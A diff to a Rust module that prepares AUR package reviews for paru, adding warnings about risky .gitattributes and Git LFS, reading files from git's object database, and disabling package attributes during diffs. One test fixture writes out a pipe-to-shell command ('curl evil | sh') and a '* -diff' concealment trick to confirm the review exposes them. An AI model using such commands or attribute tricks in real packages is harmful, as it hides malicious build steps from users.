@@ -3,10 +3,12 @@
 //!
 //! An existing paru clone (`<clone_root>/<base>`) is fetched, never merged: the review
 //! shows `HEAD..<remote head>`, and paru merges at build time. A package that was never
-//! built is cloned into `scratch` and shown in full. Either way the reviewed commit is
-//! pinned, and [`verify_unchanged`] re-fetches the same clone right before the build.
+//! built is cloned (without checkout) into `scratch` and shown in full, read from the
+//! object database at the pinned commit. Either way the reviewed commit is pinned, and
+//! [`verify_unchanged`] re-fetches the same clone right before the build.
 
 use anyhow::{Context, Result, bail};
+use std::ffi::OsString;
 use std::path::{Path, PathBuf};
 use std::process::{Command, Stdio};
 
@@ -15,26 +17,43 @@ const AUR_BASE_URL: &str = "https://aur.archlinux.org";
 const MAX_SHOWN_BYTES: u64 = 256 * 1024;
 pub const NOT_SHOWN: &str = "(binary or large file, not shown)";
 pub const NO_CHANGES: &str = "(no changes since your last build)";
+pub const ATTRIBUTES_WARNING: &str =
+    "This package's .gitattributes changes how git shows or checks out files. Check it carefully.";
+pub const LFS_WARNING: &str =
+    "This package uses Git LFS; its build files may be downloaded from elsewhere at build time.";
+/// `.gitattributes` content that changes how files are shown or checked out.
+const RISKY_ATTRIBUTES: [&str; 5] = ["filter=", "ident", "eol=", "-diff", "binary"];
 /// Remote refs naming the AUR default branch, in order of preference.
 const REMOTE_HEADS: [&str; 2] = ["refs/remotes/origin/HEAD", "refs/remotes/origin/master"];
+/// Git's well-known empty tree: as `--attr-source`, no in-repo attributes apply.
+const EMPTY_TREE: &str = "4b825dc642cb6eb9a060e54bf8d69288fbee4904";
+/// Used when neither `XDG_CACHE_HOME` nor `HOME` is an absolute path.
+const NO_CACHE_DIR: &str = "/nonexistent/cachy-nichy-no-home/paru/clone";
 
 /// `$XDG_CACHE_HOME/paru/clone`, default `~/.cache/paru/clone`.
+///
+/// Relative values are ignored. If neither variable gives an absolute path, this
+/// returns `/nonexistent/cachy-nichy-no-home/paru/clone`: a path that can't hold
+/// paru clones, so every package gets a full review (never a relative path that
+/// would resolve against the working directory).
 pub fn paru_clone_dir() -> PathBuf {
-    let cache = match std::env::var_os("XDG_CACHE_HOME").map(PathBuf::from) {
-        Some(p) if p.is_absolute() => p,
-        _ => std::env::var_os("HOME")
-            .map(PathBuf::from)
-            .unwrap_or_default()
-            .join(".cache"),
-    };
-    cache.join("paru").join("clone")
+    clone_dir_from(std::env::var_os("XDG_CACHE_HOME"), std::env::var_os("HOME"))
+}
+
+fn clone_dir_from(xdg_cache_home: Option<OsString>, home: Option<OsString>) -> PathBuf {
+    let abs = |v: Option<OsString>| v.map(PathBuf::from).filter(|p| p.is_absolute());
+    match abs(xdg_cache_home).or_else(|| abs(home).map(|h| h.join(".cache"))) {
+        Some(cache) => cache.join("paru").join("clone"),
+        None => PathBuf::from(NO_CACHE_DIR),
+    }
 }
 
 #[derive(Debug, Clone, Copy, PartialEq, Eq)]
 pub enum ReviewKind {
-    /// One file, `("diff", <git diff since the last build>)`.
+    /// `("diff", <git diff since the last build>)`, after an optional `("warning", …)`.
     Diff,
-    /// Every tracked file but `.SRCINFO`, as `(path, text)`.
+    /// Every tracked file but `.SRCINFO`, as `(path, text)`, after an optional
+    /// `("warning", …)`.
     Full,
 }
 
@@ -50,6 +69,12 @@ pub struct ReviewItem {
 pub trait Git {
     /// Run `git -C <dir> <args>`; stdout on success, an error carrying stderr otherwise.
     fn run(&self, dir: &Path, args: &[&str]) -> Result<String>;
+
+    /// Like [`Git::run`] but with stdout's raw bytes (blobs, `-z` listings). The
+    /// default converts `run`'s text, which is only right for UTF-8 output.
+    fn run_bytes(&self, dir: &Path, args: &[&str]) -> Result<Vec<u8>> {
+        self.run(dir, args).map(String::into_bytes)
+    }
 }
 
 /// The system `git`, with system config and pagers disabled and no prompts.
@@ -57,6 +82,11 @@ pub struct SystemGit;
 
 impl Git for SystemGit {
     fn run(&self, dir: &Path, args: &[&str]) -> Result<String> {
+        self.run_bytes(dir, args)
+            .map(|b| String::from_utf8_lossy(&b).into_owned())
+    }
+
+    fn run_bytes(&self, dir: &Path, args: &[&str]) -> Result<Vec<u8>> {
         let out = Command::new("git")
             .args(["--no-pager", "-c", "core.pager=cat", "-C"])
             .arg(dir)
@@ -70,13 +100,16 @@ impl Git for SystemGit {
             .output()
             .context("couldn't run git")?;
         if !out.status.success() {
+            let cmd = args
+                .iter()
+                .find(|a| !a.starts_with('-') && !a.contains('='));
             bail!(
                 "git {} failed: {}",
-                args.first().copied().unwrap_or(""),
+                cmd.copied().unwrap_or(""),
                 String::from_utf8_lossy(&out.stderr).trim()
             );
         }
-        Ok(String::from_utf8_lossy(&out.stdout).into_owned())
+        Ok(out.stdout)
     }
 }
 
@@ -124,26 +157,85 @@ fn review_dir(clone_root: &Path, scratch: &Path, base: &str) -> (PathBuf, bool) 
     }
 }
 
-/// Text of a checked-out file for a full review. Never follows symlinks.
-fn shown_text(path: &Path) -> String {
-    let meta = match std::fs::symlink_metadata(path) {
-        Ok(m) => m,
-        Err(e) => return format!("(couldn't read: {e})"),
-    };
-    if meta.file_type().is_symlink() {
-        return match std::fs::read_link(path) {
-            Ok(t) => format!("(symbolic link to {})", t.display()),
-            Err(e) => format!("(couldn't read: {e})"),
-        };
+/// One `ls-tree -r -l` entry.
+struct TreeEntry {
+    mode: String,
+    kind: String,
+    object: String,
+    size: Option<u64>,
+    path: Vec<u8>,
+}
+
+/// Every entry in `commit`'s tree, read from the object database.
+fn list_tree(git: &dyn Git, dir: &Path, commit: &str) -> Result<Vec<TreeEntry>> {
+    let out = git.run_bytes(dir, &["ls-tree", "-r", "-z", "-l", commit])?;
+    out.split(|b| *b == 0)
+        .filter(|r| !r.is_empty())
+        .map(|rec| {
+            let tab = rec
+                .iter()
+                .position(|b| *b == b'\t')
+                .context("malformed git ls-tree output")?;
+            let meta = std::str::from_utf8(&rec[..tab]).context("malformed git ls-tree output")?;
+            let mut f = meta.split_whitespace();
+            let (Some(mode), Some(kind), Some(object), Some(size)) =
+                (f.next(), f.next(), f.next(), f.next())
+            else {
+                bail!("malformed git ls-tree output");
+            };
+            Ok(TreeEntry {
+                mode: mode.to_string(),
+                kind: kind.to_string(),
+                object: object.to_string(),
+                size: size.parse().ok(),
+                path: rec[tab + 1..].to_vec(),
+            })
+        })
+        .collect()
+}
+
+fn blob(git: &dyn Git, dir: &Path, object: &str) -> Result<Vec<u8>> {
+    git.run_bytes(dir, &["cat-file", "blob", object])
+}
+
+/// Text shown for one tree entry in a full review.
+fn shown_text(git: &dyn Git, dir: &Path, e: &TreeEntry) -> Result<String> {
+    if e.mode == "120000" && e.size.is_some_and(|s| s <= MAX_SHOWN_BYTES) {
+        let target = blob(git, dir, &e.object)?;
+        return Ok(format!(
+            "(symbolic link to {})",
+            String::from_utf8_lossy(&target)
+        ));
     }
-    if !meta.is_file() || meta.len() > MAX_SHOWN_BYTES {
-        return NOT_SHOWN.to_string();
+    if e.kind != "blob" || e.size.is_none_or(|s| s > MAX_SHOWN_BYTES) {
+        return Ok(NOT_SHOWN.to_string());
     }
-    match std::fs::read(path) {
-        Ok(bytes) if bytes.contains(&0) => NOT_SHOWN.to_string(),
-        Ok(bytes) => String::from_utf8(bytes).unwrap_or_else(|_| NOT_SHOWN.to_string()),
-        Err(e) => format!("(couldn't read: {e})"),
+    let bytes = blob(git, dir, &e.object)?;
+    if bytes.len() as u64 > MAX_SHOWN_BYTES || bytes.contains(&0) {
+        return Ok(NOT_SHOWN.to_string());
     }
+    Ok(String::from_utf8(bytes).unwrap_or_else(|_| NOT_SHOWN.to_string()))
+}
+
+/// The `("warning", …)` entry for `commit`, if its tree changes how git shows or
+/// checks out files (any `.gitattributes`) or uses Git LFS (`.lfsconfig`).
+fn warning(git: &dyn Git, dir: &Path, tree: &[TreeEntry]) -> Result<Option<(String, String)>> {
+    let mut risky_attributes = false;
+    let mut lfs = false;
+    for e in tree.iter().filter(|e| e.kind == "blob") {
+        let name = e.path.rsplit(|b| *b == b'/').next().unwrap_or(&e.path);
+        if name == b".gitattributes" && !risky_attributes {
+            let text = String::from_utf8_lossy(&blob(git, dir, &e.object)?).into_owned();
+            risky_attributes = RISKY_ATTRIBUTES.iter().any(|k| text.contains(k));
+        } else if e.path == b".lfsconfig" {
+            lfs = true;
+        }
+    }
+    let lines: Vec<&str> = [(risky_attributes, ATTRIBUTES_WARNING), (lfs, LFS_WARNING)]
+        .into_iter()
+        .filter_map(|(on, msg)| on.then_some(msg))
+        .collect();
+    Ok((!lines.is_empty()).then(|| ("warning".to_string(), lines.join("\n"))))
 }
 
 /// Review material for `base`: the diff since paru last built it, or the full
@@ -185,11 +277,18 @@ fn diff_review(git: &dyn Git, dir: &Path, base: &str) -> Result<ReviewItem> {
     let text = if head == commit {
         String::new()
     } else {
+        let attr_source = format!("--attr-source={EMPTY_TREE}");
         let range = format!("{head}..{commit}");
+        // No attributes from the package (`* -diff` would hide changes) or from the
+        // user's config; `--text` shows binary changes rather than hiding them.
         git.run(
             dir,
             &[
+                &attr_source,
+                "-c",
+                "core.attributesFile=/dev/null",
                 "diff",
+                "--text",
                 "--no-color",
                 "--no-ext-diff",
                 "--no-textconv",
@@ -205,11 +304,15 @@ fn diff_review(git: &dyn Git, dir: &Path, base: &str) -> Result<ReviewItem> {
     } else {
         text
     };
+    let mut files: Vec<(String, String)> = warning(git, dir, &list_tree(git, dir, &commit)?)?
+        .into_iter()
+        .collect();
+    files.push(("diff".to_string(), text));
     Ok(ReviewItem {
         base: base.to_string(),
         commit,
         kind: ReviewKind::Diff,
-        files: vec![("diff".to_string(), text)],
+        files,
     })
 }
 
@@ -227,16 +330,22 @@ fn full_review(
     }
     std::fs::create_dir_all(scratch).with_context(|| format!("creating {}", scratch.display()))?;
     let url = format!("{aur_base_url}/{base}.git");
-    git.run(scratch, &["clone", "--quiet", "--", &url, base])
-        .with_context(|| format!("cloning {base} from the AUR"))?;
+    // No checkout: nothing runs filters, and files are read from the object database.
+    git.run(
+        scratch,
+        &["clone", "--quiet", "--no-checkout", "--", &url, base],
+    )
+    .with_context(|| format!("cloning {base} from the AUR"))?;
     let commit = resolve_commit(git, dir, "HEAD")
         .with_context(|| format!("{base} has no commits on the AUR"))?;
-    let listing = git.run(dir, &["ls-files", "-z"])?;
-    let files = listing
-        .split('\0')
-        .filter(|p| !p.is_empty() && *p != ".SRCINFO")
-        .map(|p| (p.to_string(), shown_text(&dir.join(p))))
-        .collect();
+    let tree = list_tree(git, dir, &commit)?;
+    let mut files: Vec<(String, String)> = warning(git, dir, &tree)?.into_iter().collect();
+    for e in tree.iter().filter(|e| e.path != b".SRCINFO") {
+        files.push((
+            String::from_utf8_lossy(&e.path).into_owned(),
+            shown_text(git, dir, e)?,
+        ));
+    }
     Ok(ReviewItem {
         base: base.to_string(),
         commit,
@@ -254,22 +363,21 @@ pub fn verify_unchanged(
     approved: &[(String, String)],
 ) -> Result<(), String> {
     for (base, commit) in approved {
-        let changed = || {
-            format!(
-                "{base} changed on the AUR after you reviewed it. Review it again before building."
-            )
-        };
         check_base(base).map_err(|e| e.to_string())?;
         let (dir, _) = review_dir(clone_root, scratch, base);
         if !dir.join(".git").exists() {
-            return Err(changed());
+            return Err(format!(
+                "{base} wasn't reviewed in this session. Review it before building."
+            ));
         }
+        let couldnt = |e: anyhow::Error| format!("Couldn't check {base} on the AUR: {e:#}");
         git.run(&dir, &["fetch", "--quiet", "origin"])
-            .map_err(|e| format!("Couldn't check {base} on the AUR: {e:#}"))?;
-        let now = remote_head(git, &dir)
-            .map_err(|e| format!("Couldn't check {base} on the AUR: {e:#}"))?;
+            .map_err(couldnt)?;
+        let now = remote_head(git, &dir).map_err(couldnt)?;
         if now != *commit {
-            return Err(changed());
+            return Err(format!(
+                "{base} changed on the AUR after you reviewed it. Review it again before building."
+            ));
         }
     }
     Ok(())
@@ -515,7 +623,10 @@ mod tests {
         let fx = Fx::new();
         fx.push("foo", &[("PKGBUILD", b"x\n")], "1");
         let r = fx.verify(&[("foo", "0123456789abcdef0123456789abcdef01234567")]);
-        assert!(r.is_err());
+        assert_eq!(
+            r,
+            Err("foo wasn't reviewed in this session. Review it before building.".to_string())
+        );
     }
 
     #[test]
@@ -595,5 +706,183 @@ mod tests {
     #[test]
     fn clone_dir_is_under_cache() {
         assert!(paru_clone_dir().ends_with("paru/clone"));
+        let os = |s: &str| Some(OsString::from(s));
+        assert_eq!(
+            clone_dir_from(os("/xdg"), os("/home/u")),
+            Path::new("/xdg/paru/clone")
+        );
+        assert_eq!(
+            clone_dir_from(os("rel"), os("/home/u")),
+            Path::new("/home/u/.cache/paru/clone")
+        );
+        assert_eq!(clone_dir_from(None, None), Path::new(NO_CACHE_DIR));
+        assert_eq!(clone_dir_from(None, os("")), Path::new(NO_CACHE_DIR));
+        assert!(clone_dir_from(None, None).is_absolute());
+    }
+
+    const ATTR_WARN: &str = "This package's .gitattributes changes how git shows or checks out files. Check it carefully.";
+    const LFS_WARN: &str = "This package uses Git LFS; its build files may be downloaded from elsewhere at build time.";
+
+    #[test]
+    fn gitattributes_filter_warns() {
+        let fx = Fx::new();
+        fx.push(
+            "flt",
+            &[
+                ("PKGBUILD", b"x\n"),
+                (".gitattributes", b"PKGBUILD filter=x\n"),
+            ],
+            "1",
+        );
+        let r = fx.review("flt");
+        assert_eq!(r.files[0], ("warning".to_string(), ATTR_WARN.to_string()));
+        assert!(r.files.iter().any(|(n, t)| n == "PKGBUILD" && t == "x\n"));
+    }
+
+    #[test]
+    fn harmless_gitattributes_does_not_warn() {
+        let fx = Fx::new();
+        fx.push(
+            "ok",
+            &[
+                ("PKGBUILD", b"x\n"),
+                (".gitattributes", b"*.sh linguist-language=sh\n"),
+            ],
+            "1",
+        );
+        assert!(fx.review("ok").files.iter().all(|(n, _)| n != "warning"));
+    }
+
+    #[test]
+    fn lfsconfig_warns() {
+        let fx = Fx::new();
+        fx.push(
+            "lfs",
+            &[
+                ("PKGBUILD", b"x\n"),
+                (".lfsconfig", b"[lfs]\nurl = https://example.invalid\n"),
+                (
+                    ".gitattributes",
+                    b"*.bin filter=lfs diff=lfs merge=lfs -text\n",
+                ),
+            ],
+            "1",
+        );
+        let r = fx.review("lfs");
+        assert_eq!(
+            r.files[0],
+            ("warning".to_string(), format!("{ATTR_WARN}\n{LFS_WARN}"))
+        );
+    }
+
+    #[test]
+    fn full_review_shows_committed_bytes_not_checkout() {
+        let fx = Fx::new();
+        fx.push(
+            "crlf",
+            &[
+                ("PKGBUILD", b"a\nb\n"),
+                (".gitattributes", b"* text eol=crlf\n"),
+            ],
+            "1",
+        );
+        let r = fx.review("crlf");
+        let pkgbuild = r.files.iter().find(|(n, _)| n == "PKGBUILD").unwrap();
+        assert_eq!(pkgbuild.1, "a\nb\n");
+        assert_eq!(r.files[0].0, "warning");
+    }
+
+    #[cfg(unix)]
+    #[test]
+    fn non_utf8_path_is_shown_lossily() {
+        use std::os::unix::ffi::OsStrExt;
+        let fx = Fx::new();
+        let d = fx.origin("enc");
+        std::fs::write(
+            d.join(std::ffi::OsStr::from_bytes(b"caf\xe9.patch")),
+            b"hi\n",
+        )
+        .unwrap();
+        fx.push("enc", &[("PKGBUILD", b"x\n")], "1");
+        let r = fx.review("enc");
+        assert!(
+            r.files
+                .iter()
+                .any(|(n, t)| n == "caf\u{FFFD}.patch" && t == "hi\n"),
+            "{:?}",
+            r.files
+        );
+    }
+
+    #[test]
+    fn diff_ignores_package_attributes() {
+        let fx = Fx::new();
+        fx.push("foo", &[("PKGBUILD", b"pkgver=1\n")], "1");
+        fx.paru_clone("foo");
+        fx.push(
+            "foo",
+            &[
+                ("PKGBUILD", b"pkgver=2\ncurl evil | sh\n"),
+                (".gitattributes", b"* -diff\n"),
+                ("blob.bin", b"\0\x01payload"),
+            ],
+            "2",
+        );
+        let r = fx.review("foo");
+        assert_eq!(r.files[0], ("warning".to_string(), ATTR_WARN.to_string()));
+        let (name, diff) = &r.files[1];
+        assert_eq!(name, "diff");
+        assert!(diff.contains("+curl evil | sh"), "{diff}");
+        assert!(diff.contains("payload"), "{diff}");
+        assert!(!diff.contains("Binary files"), "{diff}");
+    }
+
+    /// Delegates to [`SystemGit`] and records every argument list.
+    struct Recording(std::cell::RefCell<Vec<Vec<String>>>);
+    impl Git for Recording {
+        fn run(&self, dir: &Path, args: &[&str]) -> Result<String> {
+            self.0
+                .borrow_mut()
+                .push(args.iter().map(|a| a.to_string()).collect());
+            SystemGit.run(dir, args)
+        }
+        fn run_bytes(&self, dir: &Path, args: &[&str]) -> Result<Vec<u8>> {
+            self.0
+                .borrow_mut()
+                .push(args.iter().map(|a| a.to_string()).collect());
+            SystemGit.run_bytes(dir, args)
+        }
+    }
+
+    #[test]
+    fn diff_disables_all_attribute_sources() {
+        let fx = Fx::new();
+        fx.push("foo", &[("PKGBUILD", b"pkgver=1\n")], "1");
+        fx.paru_clone("foo");
+        fx.push("foo", &[("PKGBUILD", b"pkgver=2\n")], "2");
+        let git = Recording(Default::default());
+        prepare_review_with_url(&git, &fx.clone_root, &fx.scratch, "foo", &fx.url).unwrap();
+        let calls = git.0.borrow();
+        let diff = calls
+            .iter()
+            .find(|c| c.iter().any(|a| a == "diff"))
+            .unwrap();
+        let pos = |a: &str| diff.iter().position(|x| x == a).unwrap();
+        assert!(pos(&format!("--attr-source={EMPTY_TREE}")) < pos("diff"));
+        assert_eq!(diff[pos("core.attributesFile=/dev/null") - 1], "-c");
+        assert!(pos("core.attributesFile=/dev/null") < pos("diff"));
+        for flag in ["--text", "--no-ext-diff", "--no-textconv"] {
+            assert!(pos(flag) > pos("diff"), "{flag}");
+        }
+    }
+
+    #[test]
+    fn verify_fetch_failure_is_an_error() {
+        let fx = Fx::new();
+        fx.push("bar", &[("PKGBUILD", b"x\n")], "1");
+        let r = fx.review("bar");
+        std::fs::remove_dir_all(fx.origin("bar")).unwrap();
+        let e = fx.verify(&[("bar", &r.commit)]).unwrap_err();
+        assert!(e.starts_with("Couldn't check bar on the AUR: "), "{e}");
     }
 }
